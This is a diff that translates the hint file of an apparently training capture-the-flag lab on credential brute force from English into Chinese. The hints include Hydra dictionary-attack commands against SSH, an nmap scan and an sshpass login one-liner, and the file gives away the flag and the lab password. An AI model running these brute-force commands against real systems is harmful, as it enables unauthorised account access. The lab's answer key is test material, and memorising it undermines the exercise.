@@ -24,86 +24,81 @@ flag: "OCR{w1nrm_brut3}"
 hints:
   - id: 1
     unlock_after_minutes: 0
-    title: "Understanding Credential Brute Force Attacks"
+    title: "理解凭据暴力破解攻击"
     text: |
-      ## Credential Brute Force Concepts
+      ## 凭据暴力破解概念
 
-      **Brute force attacks** systematically try many username/password
-      combinations to discover valid credentials. This is one of the most
-      common attack techniques against remote management services like WinRM.
+      **暴力破解攻击**会系统性地尝试大量用户名/密码组合，以找出有效凭据。这是针对 WinRM 等远程管理服务最常见的攻击手法之一。
 
-      ### Types of Brute Force Attacks
+      ### 暴力破解的类型
 
-      | Type | Description | Speed |
+      | 类型 | 说明 | 速度 |
       |------|-------------|-------|
-      | **Pure brute force** | Try every possible combination | Very slow |
-      | **Dictionary attack** | Use a wordlist of common passwords | Fast |
-      | **Credential stuffing** | Use leaked username/password pairs | Fast |
-      | **Password spraying** | Try few passwords against many users | Moderate |
-      | **Hybrid** | Wordlist + mutations (append numbers, etc.) | Moderate |
+      | **纯暴力破解** | 尝试所有可能的组合 | 极慢 |
+      | **字典攻击** | 使用常见密码字典 | 快 |
+      | **撞库（凭据填充）** | 使用泄露的用户名/密码对 | 快 |
+      | **密码喷洒** | 用少量密码尝试多个用户 | 中等 |
+      | **混合方式** | 字典 + 变形（追加数字等） | 中等 |
 
-      ### Why Brute Force Works Against WinRM
+      ### 暴力破解为何对 WinRM 有效
 
-      WinRM and other remote management services are vulnerable to brute
-      force when:
+      当出现以下情况时，WinRM 及其他远程管理服务容易遭到暴力破解：
 
-      - **Weak passwords** are used (e.g., `admin`, `password`, `qwerty`)
-      - **No account lockout** policy is configured
-      - **No rate limiting** on authentication attempts
-      - **Default credentials** haven't been changed
-      - **No multi-factor authentication** is required
+      - 使用了**弱密码**（例如 `admin`、`password`、`qwerty`）
+      - 未配置**账户锁定**策略
+      - 身份验证尝试**没有速率限制**
+      - **默认凭据**未被更改
+      - 未强制要求**多因素身份验证**
 
-      ### Real-World Attack Flow
+      ### 真实世界的攻击流程
 
-      In a penetration test, brute force typically follows this workflow:
+      在渗透测试中，暴力破解通常遵循以下流程：
 
-      1. **Discover** the remote management service (scanning)
-      2. **Enumerate** usernames (LDAP, email harvesting, OSINT)
-      3. **Select** a wordlist (common passwords, target-specific)
-      4. **Execute** the brute force attack
-      5. **Authenticate** with discovered credentials
-      6. **Demonstrate** impact (command execution, data access)
+      1. **发现**远程管理服务（扫描）
+      2. **枚举**用户名（LDAP、邮件收集、OSINT）
+      3. **选择**字典（常见密码、针对目标定制）
+      4. **执行**暴力破解攻击
+      5. **登录**（使用发现的凭据）
+      6. **演示**影响（命令执行、数据访问）
 
-      ### Ethical Considerations
+      ### 合规与伦理考量
 
-      Brute force attacks should **only** be performed:
-      - With explicit written authorization
-      - Within the agreed scope of engagement
-      - During approved testing windows
-      - With awareness of account lockout risks
+      暴力破解攻击**仅在**以下情况下才可进行：
+      - 获得明确的书面授权
+      - 在约定的项目范围内
+      - 在批准的测试时间窗口内
+      - 并清楚了解账户锁定的风险
 
   - id: 2
     unlock_after_minutes: 5
-    title: "Introduction to Hydra"
+    title: "Hydra 简介"
     text: |
-      ## Hydra - Network Login Cracker
+      ## Hydra——网络登录破解器
 
-      **Hydra** (THC-Hydra) is the most popular tool for online brute force
-      attacks. It supports over 50 protocols including SSH, FTP, HTTP, SMB,
-      RDP, and more.
+      **Hydra**（THC-Hydra）是用于在线暴力破解攻击的最流行工具。它支持 50 多种协议，包括 SSH、FTP、HTTP、SMB、RDP 等。
 
-      ### Basic Hydra Syntax
+      ### Hydra 基本语法
 
       ```bash
       hydra -l <username> -P <wordlist> <target> <protocol>
       ```
 
-      ### Key Hydra Options
+      ### Hydra 关键选项
 
-      | Option | Description |
+      | 选项 | 说明 |
       |--------|-------------|
-      | `-l <user>` | Single username |
-      | `-L <file>` | Username wordlist |
-      | `-p <pass>` | Single password |
-      | `-P <file>` | Password wordlist |
-      | `-t <n>` | Number of parallel threads |
-      | `-vV` | Very verbose output |
-      | `-f` | Stop after first valid pair found |
-      | `-s <port>` | Specify non-default port |
+      | `-l <user>` | 单个用户名 |
+      | `-L <file>` | 用户名字典 |
+      | `-p <pass>` | 单个密码 |
+      | `-P <file>` | 密码字典 |
+      | `-t <n>` | 并发线程数 |
+      | `-vV` | 非常详细的输出 |
+      | `-f` | 找到第一组有效凭据后停止 |
+      | `-s <port>` | 指定非默认端口 |
 
-      ### Supported Protocols
+      ### 支持的协议
 
-      Hydra supports many protocols relevant to WinRM testing:
+      Hydra 支持多种与 WinRM 测试相关的协议：
       ```
       ssh       - Secure Shell (used in this lab)
       winrm     - Windows Remote Management
@@ -112,7 +107,7 @@ hints:
       http-get  - HTTP Basic authentication
       ```
 
-      ### Example Commands
+      ### 示例命令
 
       ```bash
       # Single user, password wordlist, SSH
@@ -125,9 +120,9 @@ hints:
       hydra -l admin -P passwords.txt -t 4 -vV <target> ssh
       ```
 
-      ### Wordlists
+      ### 字典文件
 
-      Common wordlist locations on Kali/security distributions:
+      Kali/安全发行版上常见的字典位置：
       ```
       /usr/share/wordlists/rockyou.txt      # ~14 million passwords
       /usr/share/seclists/Passwords/         # SecLists collection
@@ -136,16 +131,15 @@ hints:
 
   - id: 3
     unlock_after_minutes: 10
-    title: "Crafting Effective Brute Force Attacks"
+    title: "构造有效的暴力破解攻击"
     text: |
-      ## Advanced Brute Force Techniques
+      ## 进阶暴力破解技巧
 
-      ### Choosing the Right Wordlist
+      ### 选择合适的字典
 
-      The key to a successful brute force is using an appropriate wordlist.
-      For this lab, the target uses a **weak, common password**.
+      暴力破解能否成功，关键在于使用合适的字典。本靶场的目标使用的是一个**弱且常见的密码**。
 
-      **Quick wordlists for common passwords:**
+      **常见密码的快速字典：**
       ```bash
       # Create a small targeted wordlist
       cat > /tmp/passwords.txt << 'WORDLIST'
@@ -165,29 +159,29 @@ hints:
       WORDLIST
       ```
 
-      ### Why Small Wordlists First
+      ### 为何先用小字典
 
-      Always start with small, targeted wordlists before large ones:
+      始终先从小而针对性的字典开始，再使用大字典：
 
-      1. **Speed** - A 20-word list completes in seconds
-      2. **Stealth** - Fewer attempts = less detection risk
-      3. **Common passwords** cover ~80% of weak credentials
-      4. **Escalate** only if the small list fails
+      1. **速度** - 20 个词的字典几秒即可完成
+      2. **隐蔽性** - 尝试次数越少，被检测的风险越低
+      3. **常见密码**可覆盖约 80% 的弱凭据
+      4. **逐步升级** - 只有小字典失败后才扩大范围
 
-      ### Understanding Hydra Output
+      ### 理解 Hydra 的输出
 
-      When hydra finds valid credentials:
+      当 hydra 找到有效凭据时：
       ```
       [22][ssh] host: <target>   login: admin   password: qwerty
       1 of 1 target successfully completed, 1 valid password found
       ```
 
-      When no credentials are found:
+      当没有找到任何凭据时：
       ```
       1 of 1 target completed, 0 valid passwords found
       ```
 
-      ### Performance Tuning
+      ### 性能调优
 
       ```bash
       # Default threads (16) - good for most cases
@@ -200,28 +194,26 @@ hints:
       hydra -l admin -P wordlist.txt -t 32 <target> ssh
       ```
 
-      ### The Target Password
+      ### 目标密码
 
-      The target in this lab uses a very common weak password that
-      appears in virtually every password wordlist. Think about the
-      most commonly used weak passwords.
+      本靶场的目标使用一个极其常见的弱密码，几乎所有密码字典中都会出现它。想一想最常用的弱密码是什么。
 
   - id: 4
     unlock_after_minutes: 15
-    title: "Step-by-Step Workflow for This Lab"
+    title: "本靶场的分步操作流程"
     text: |
-      ## Lab Workflow
+      ## 靶场操作流程
 
-      ### Step 1: Verify the Target Service
+      ### 步骤 1：确认目标服务
 
-      Confirm SSH is running on port 22:
+      确认 SSH 正在 22 端口上运行：
       ```bash
       nmap -sV -p 22 <target>
       ```
 
-      ### Step 2: Create or Locate a Wordlist
+      ### 步骤 2：创建或准备字典
 
-      Create a small wordlist with common passwords:
+      创建一份包含常见密码的小字典：
       ```bash
       cat > /tmp/passwords.txt << 'EOF'
       password
@@ -243,40 +235,40 @@ hints:
       EOF
       ```
 
-      Or use an existing wordlist:
+      或使用已有的字典：
       ```bash
       ls /usr/share/wordlists/
       ```
 
-      ### Step 3: Run Hydra Against SSH
+      ### 步骤 3：对 SSH 运行 Hydra
 
-      Execute the brute force attack:
+      执行暴力破解攻击：
       ```bash
       hydra -l admin -P /tmp/passwords.txt <target> ssh -vV -f
       ```
 
-      Flags explained:
-      - `-l admin` - Target the `admin` user
-      - `-P /tmp/passwords.txt` - Use our password wordlist
-      - `ssh` - Attack the SSH protocol
-      - `-vV` - Very verbose (show each attempt)
-      - `-f` - Stop after finding the first valid password
+      参数说明：
+      - `-l admin` - 针对 `admin` 用户
+      - `-P /tmp/passwords.txt` - 使用这份密码字典
+      - `ssh` - 攻击 SSH 协议
+      - `-vV` - 非常详细（显示每一次尝试）
+      - `-f` - 找到第一个有效密码后停止
 
-      ### Step 4: Note the Discovered Credentials
+      ### 步骤 4：记录发现的凭据
 
-      When hydra finds the password, it will display:
+      当 hydra 找到密码时，它会显示：
       ```
       [22][ssh] host: <target>   login: admin   password: <found>
       ```
 
-      ### Step 5: Authenticate with Discovered Credentials
+      ### 步骤 5：使用发现的凭据登录
 
       ```bash
       ssh admin@<target>
       ```
-      Enter the password hydra discovered.
+      输入 hydra 发现的密码。
 
-      ### Step 6: Retrieve the Flag
+      ### 步骤 6：获取 Flag
 
       ```bash
       cat /home/admin/flag.txt
@@ -284,17 +276,17 @@ hints:
 
   - id: 5
     unlock_after_minutes: 20
-    title: "Exact Commands for This Lab"
+    title: "本靶场的具体命令"
     text: |
-      ## Commands to Complete This Lab
+      ## 完成本靶场的命令
 
-      ### 1. Scan the Target
+      ### 1. 扫描目标
 
       ```bash
       nmap -sV -p 22 <target>
       ```
 
-      ### 2. Create the Password Wordlist
+      ### 2. 创建密码字典
 
       ```bash
       cat > /tmp/passwords.txt << 'EOF'
@@ -308,45 +300,43 @@ hints:
       EOF
       ```
 
-      The password `qwerty` is included in this wordlist.
+      密码 `qwerty` 就包含在这份字典中。
 
-      ### 3. Run Hydra
+      ### 3. 运行 Hydra
 
       ```bash
       hydra -l admin -P /tmp/passwords.txt <target> ssh -vV -f
       ```
 
-      ### 4. Authenticate with Found Credentials
+      ### 4. 使用找到的凭据登录
 
       ```bash
       ssh admin@<target>
       ```
-      Password: `qwerty`
+      密码：`qwerty`
 
-      ### 5. Retrieve the Flag
+      ### 5. 获取 Flag
 
       ```bash
       cat /home/admin/flag.txt
       ```
 
-      ### 6. Exit
+      ### 6. 退出
 
       ```bash
       exit
       ```
 
-      ### Alternative: Using rockyou.txt
+      ### 备选方案：使用 rockyou.txt
 
-      If you prefer using the standard rockyou wordlist:
+      如果你更想使用标准的 rockyou 字典：
       ```bash
       hydra -l admin -P /usr/share/wordlists/rockyou.txt <target> ssh -t 4 -f
       ```
 
-      > **Note:** rockyou.txt contains ~14 million passwords and will
-      > take much longer. The password `qwerty` appears early in
-      > rockyou.txt, so it should still be found relatively quickly.
+      > **注意：** rockyou.txt 包含约 1400 万个密码，耗时会明显更长。密码 `qwerty` 在 rockyou.txt 中出现得较早，因此仍应能较快找到。
 
-      ### Alternative One-Liner for Flag Retrieval
+      ### 备选方案：获取 Flag 的一行命令
 
       ```bash
       sshpass -p 'qwerty' ssh -o StrictHostKeyChecking=no admin@<target> 'cat /home/admin/flag.txt'
@@ -354,23 +344,23 @@ hints:
 
   - id: 6
     unlock_after_minutes: 25
-    title: "Complete Solution Walkthrough"
+    title: "完整解题过程"
     text: |
-      ## Full Solution Walkthrough
+      ## 完整解题过程
 
-      ### Step 1: Verify SSH Service
+      ### 步骤 1：确认 SSH 服务
 
       ```bash
       nmap -sV -p 22 <target>
       ```
 
-      **Expected Output:**
+      **预期输出：**
       ```
       PORT   STATE SERVICE VERSION
       22/tcp open  ssh     OpenSSH 8.9p1 Ubuntu
       ```
 
-      ### Step 2: Create Wordlist
+      ### 步骤 2：创建字典
 
       ```bash
       cat > /tmp/passwords.txt << 'EOF'
@@ -384,13 +374,13 @@ hints:
       EOF
       ```
 
-      ### Step 3: Run Hydra Brute Force
+      ### 步骤 3：运行 Hydra 暴力破解
 
       ```bash
       hydra -l admin -P /tmp/passwords.txt <target> ssh -vV -f
       ```
 
-      **Expected Output:**
+      **预期输出：**
       ```
       Hydra v9.5 (c) 2023 by van Hauser/THC & David Maciejak
 
@@ -406,9 +396,9 @@ hints:
       1 of 1 target successfully completed, 1 valid password found
       ```
 
-      **The discovered credentials are: admin / qwerty**
+      **发现的凭据为：admin / qwerty**
 
-      ### Step 4: Authenticate
+      ### 步骤 4：登录
 
       ```bash
       ssh admin@<target>
@@ -419,7 +409,7 @@ hints:
       admin@target:~$
       ```
 
-      ### Step 5: Retrieve the Flag
+      ### 步骤 5：获取 Flag
 
       ```bash
       cat /home/admin/flag.txt
@@ -429,19 +419,17 @@ hints:
       OCR{...}
       ```
 
-      ### Summary
+      ### 小结
 
-      | Step | Tool | Result |
+      | 步骤 | 工具 | 结果 |
       |------|------|--------|
-      | 1 | Nmap | SSH detected on port 22 |
-      | 2 | Manual | Created password wordlist |
-      | 3 | Hydra | Discovered password: qwerty |
-      | 4 | SSH | Authenticated successfully |
-      | 5 | cat | Flag retrieved |
+      | 1 | Nmap | 发现 22 端口上的 SSH |
+      | 2 | 手动 | 创建密码字典 |
+      | 3 | Hydra | 发现密码：qwerty |
+      | 4 | SSH | 成功登录 |
+      | 5 | cat | 获取 Flag |
 
-      The weak password `qwerty` was found within seconds using
-      a small wordlist. This demonstrates why strong password
-      policies are essential for remote management services.
+      使用一份小字典，弱密码 `qwerty` 在几秒内就被找到。这说明对于远程管理服务而言，强密码策略至关重要。
 
 credentials:
   - username: "admin"
